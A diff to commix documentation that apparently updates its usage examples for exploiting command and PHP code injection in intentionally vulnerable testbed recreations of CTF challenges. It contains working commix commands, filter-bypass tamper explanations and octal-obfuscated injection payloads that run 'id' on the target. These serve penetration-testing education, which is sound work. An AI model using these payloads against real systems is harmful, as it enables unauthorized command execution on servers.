@@ -12,6 +12,12 @@ This broad compatibility allows penetration testers and security researchers to 
 
 This document presents a curated collection of commix usage examples targeting various intentionally vulnerable applications. 
 
+> [!NOTE]
+> The outputs below are captures from the build that was current when each example was written. The
+> number of HTTP(S) requests, the payload tokens and the paths a payload writes to change between
+> builds and between installations of the same target, so a run of the same command today can report
+> a different total with the same findings.
+
 | #  | Target application                                   | Description                                                                                       |
 |----|----------------------------------------------------|-------------------------------------------------------------------------------------------------|
 | 1  | [Damn Vulnerable Web Application (DVWA)](http://www.dvwa.co.uk/)  | A deliberately vulnerable PHP/MySQL web app designed to practice and test common web vulnerabilities, including command injection at various security levels. |
@@ -575,37 +581,35 @@ letter, digit or underscore would be read as a longer, different (and empty) var
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/ctf/dojo30_terminal_isolation.php" \
---data="output=echo" --tamper="space2ifsraw,cmd2redir" --skip-calc --os-cmd="id"
+--data="output=echo%20" --tamper="space2ifsraw" --os-cmd="id"
 ```
 
 **PoC (verified against [commix-testbed's own recreation](https://github.com/commixproject/commix-testbed/blob/master/scenarios/ctf/dojo30_terminal_isolation.php)
 of the challenge's filter, the live Dojo target no longer being reachable for automated testing):**
-`--data`'s literal `echo%20` supplies the one real space the "cmd arg" split needs, `*` marks where
-commix's own payload goes (with nothing else around it to keep that payload itself whitespace-free),
-and `--skip-calc` drops the `+` the default proof-of-execution check would otherwise need. Left
-unrestricted, only results-based confirms - boolean/time/file-based all need `${...}`, which the same
-brace block catches:
+`--data`'s `echo%20` is the parameter's own value and supplies the one real space the "cmd arg" split
+needs: commix places its payload right after that value, and `space2ifsraw` rewrites only the
+payload's own spaces (into `$IFS$9`), so the value still splits into exactly `echo` and one argument.
+Inside the template's double quotes the separator is plain text - what runs is the `$(...)`
+substitution - so the first separator tried already confirms. The default proof-of-execution check
+needs nothing extra either: its `+` is not among the characters the filter replaces, and commix sends
+it URL-encoded (`%2B`) in the POST body, where it is not read back as a space. Left unrestricted, only
+results-based confirms - boolean/time/file-based all need `${...}`, which the same brace block catches:
 
 ```text
-Identified the following injection point(s) with a total of 7 HTTP(S) requests:
+Identified the following injection point(s) with a total of 96 HTTP(S) requests:
 Parameter: output (POST)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: echo ;echo$IFS$9OVJYGY$(echo$IFS$9OVJYGY)OVJYGY;
-[19:44:59] [info] Fetching the target environment.
+ * Payload: echo ;printf %s\\40 BZXVCQ$((94+98))$(printf BZXVCQ)BZXVCQ;
+[09:51:21] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell type: 'POSIX'
-[19:44:59] [info] Executing operating system command: 'id'.
+[09:51:21] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
 
 > [!NOTE]
-> - `--os-cmd`'s own value is whitespace-free too, once `cmd2redir` rewrites it: `cat<>path` (rather
->   than `cat path`) opens the path for reading and writing and attaches it as the command's stdin, so
->   `cat` given no positional argument at all reads it from there instead. This needs the file writable
->   by the process, not just readable - the tamper is of no use, and a plain `cat path` remains the
->   right choice, wherever whitespace is not the thing being avoided.
-> - See [Command injection testbeds](Command-injection-testbeds) for the original challenge link.
+> See [Command injection testbeds](Command-injection-testbeds) for the original challenge link.
 
 ---
 
@@ -619,14 +623,15 @@ No existing tamper cleared this: `ansiquote` already hides command names and pat
 strings, but it uses **hex** escapes (`$'\x63\x61\x74'`) - and the `x` in `\x` is itself a letter, so
 a filter blocking every letter catches it too. `ansiquoteoctal` does the same rewrite with **octal**
 escapes (`$'\143\141\164'`) instead, which spell no letter at all. Combined with the existing
-`--skip-calc` switch (which drops the `+` the default proof-of-execution check would otherwise need),
-this clears the filter with no other technique restriction required - the other three techniques
+`--skip-calc` switch (which drops the `+` the default proof-of-execution check would otherwise need)
+and `printf2echo` (the default `printf` printer writes a `%` this filter also blocks), this clears
+the filter with no other technique restriction required - the other three techniques
 fail cleanly on their own, since boolean/time/file-based all need `=` or `-` for assignment and test
 operators that this filter also blocks.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/ctf/dojo36_shell_escape.php?cmd=id" \
---tamper="ansiquoteoctal" --skip-calc --os-cmd="id"
+--tamper="ansiquoteoctal,printf2echo" --skip-calc --os-cmd="id"
 ```
 
 **PoC (verified against [commix-testbed's own recreation](https://github.com/commixproject/commix-testbed/blob/master/scenarios/ctf/dojo36_shell_escape.php)
@@ -635,19 +640,19 @@ left unrestricted, only results-based confirms - exactly as expected, since it's
 whose payload needs neither `=` nor `-`:
 
 ```text
-Identified the following injection point(s) with a total of 64 HTTP(S) requests:
+Identified the following injection point(s) with a total of 98 HTTP(S) requests:
 Parameter: cmd (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: $'\151\144';$'\145\143\150\157' $'\124\123\117\123\131\130'$($'\145\143\150\157' $'\124\123\117\123\131\130')$'\124\123\117\123\131\130';
+ * Payload: $'\151\144';$'\145\143\150\157' $'\112\127\111\111\104\102'$($'\145\143\150\157' $'\112\127\111\111\104\102')$'\112\127\111\111\104\102';
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: $'\151\144';$'\145\143\150\157' $'\113\104\101\122\101\132' >$'\057\166\141\162\057\167\167\167\057\150\164\155\154\057\113\104\101\122\101\132\056\164\170\164';
-[19:32:15] [info] Fetching the target environment.
+ * Payload: $'\151\144';$'\145\143\150\157' $'\130\107\123\115\125\124' >$'\057\166\141\162\057\167\167\167\057\143\157\155\155\151\170\055\164\145\163\164\142\145\144\056\143\157\155\057\160\165\142\154\151\143\137\150\164\155\154\057\130\107\123\115\125\124\056\164\170\164';
+[11:48:24] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell type: 'POSIX'
-[19:32:15] [info] Executing operating system command: 'id'.
+[11:48:24] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
 
@@ -888,28 +893,26 @@ of the challenge's filter, the live Root-Me target sitting behind its own anti-a
 door):**
 
 ```text
-Identified the following injection point(s) with a total of 58 HTTP(S) requests:
+Identified the following injection point(s) with a total of 66 HTTP(S) requests:
 Parameter: code (GET)
  * Technique: Results-based
  * Type: Classic code injection
- * Payload: ___.[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\160\162\151\156\164\146","\045\163",`\145\143\150\157 \131\106\112\126\130\123`.`\145\143\150\157 $((43+89))`.`\145\143\150\157 \131\106\112\126\130\123`.`\145\143\150\157 \131\106\112\126\130\123`)][1];;
+ * Payload: ___.[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\160\162\151\156\164\146","\045\163",`\145\143\150\157 \124\106\111\112\130\104`.`\145\143\150\157 \$((57+80))`.`\145\143\150\157 \124\106\111\112\130\104`.`\145\143\150\157 \124\106\111\112\130\104`)][1];
 
  * Technique: Boolean-based
  * Type: Blind code injection
- * Payload: ___.(([$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\163\164\162\154\145\156",[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\162\164\162\151\155",`\145\143\150\157 \130\117\116\125\112\122`)][1])][1]==6)?"":9256)
+ * Payload: ___.(([$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\163\164\162\154\145\156",[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\162\164\162\151\155",`\145\143\150\157 \116\126\122\111\131\111`, [$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\143\150\162",10)][1])][1])][1]==6)?"":9256)
 
  * Technique: Time-based
  * Type: Blind code injection
- * Payload: ___.[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\163\154\145\145\160",5*(6==[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\163\164\162\154\145\156",[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\162\164\162\151\155",`\145\143\150\157 \103\112\124\110\116\130`)][1])][1]))][1]
+ * Payload: ___.[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\163\154\145\145\160",5*(6==[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\163\164\162\154\145\156",[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\162\164\162\151\155",`\145\143\150\157 \131\103\107\102\102\101`, [$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\143\150\162",10)][1])][1])][1]))][1]
 
  * Technique: File-based
  * Type: Blind code injection
- * Payload: ___.`\145\143\150\157 \127\113\115\131\111\124 >/\166\141\162/\167\167\167/\150\164\155\154/\127\113\115\131\111\124.\164\170\164`
-[17:04:39]
-[19:50:04] [info] Fetching the target environment.
+ * Payload: ___.`\145\143\150\157 \105\107\126\126\122\112 >/\166\141\162/\167\167\167/\143\157\155\155\151\170-\164\145\163\164\142\145\144.\143\157\155/\160\165\142\154\151\143_\150\164\155\154/\105\107\126\126\122\112.\164\170\164`
+[08:32:13] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
-Command shell type: 'POSIX'
-[19:50:04] [info] Executing operating system command: 'id'.
+[08:32:13] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
 
